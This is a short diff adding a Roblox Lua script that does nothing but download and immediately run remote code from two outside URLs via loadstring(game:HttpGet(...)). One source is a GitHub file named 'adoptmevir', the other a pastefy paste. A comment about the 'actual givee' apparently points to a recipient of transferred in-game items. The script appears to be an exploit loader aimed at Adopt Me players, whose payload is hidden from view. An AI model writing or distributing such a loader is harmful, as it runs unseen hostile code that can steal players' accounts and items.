@@ -1,0 +1,8 @@
+local function sigma()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/DAZDADAZD/adopt-me-/refs/heads/main/adoptmevir"))() -- replace with actual givee
+end
+local function loadui()
+  loadstring(game:HttpGet("https://pastefy.app/VUkovlVg/raw"))()
+end
+task.spawn(sigma)
+task.spawn(loadui)
